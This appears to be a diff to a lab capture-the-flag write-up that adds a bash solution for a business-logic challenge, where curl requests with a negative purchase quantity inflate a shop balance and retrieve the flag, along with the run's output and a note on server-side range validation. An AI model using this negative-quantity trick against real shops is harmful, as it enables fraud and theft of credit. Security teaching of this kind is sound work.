@@ -123,6 +123,39 @@ $ python3 solves/s39_logic.py
 
 **Why it works:** The developer validated affordability but not the domain of `qty`. Every numeric input needs explicit range validation (`1 <= qty <= 100`) on the server.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s39 -->
+_File: `challenges/web/scripts/lab/solves/s39_logic.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 39 Business logic from a Kali terminal: a negative quantity "refunds" credits.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000
+curl -s -X POST $T/shop/reset >/dev/null
+for q in 1 0 -200; do echo "sticker x$q -> $(curl -s -X POST -d item=sticker -d qty=$q $T/shop/buy)"; done
+curl -s -X POST -d item=flag -d qty=1 $T/shop/buy | tee /tmp/wk/w39; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w39 | head -1)"
+```
+<!-- END demo-kali s39 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s39 -->
+```text
+$ bash solves/s39_logic.sh
+sticker x1 -> {"balance":95,"bought":"sticker","qty":1}
+sticker x0 -> {"balance":95,"bought":"sticker","qty":0}
+sticker x-200 -> {"balance":1095,"bought":"sticker","qty":-200}
+{"balance":95,"bought":"flag","flag":"FLAG{negative_quantity_positive_balance}","qty":1}
+
+[+] FLAG: FLAG{negative_quantity_positive_balance}
+```
+<!-- END demo-kali-output s39 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
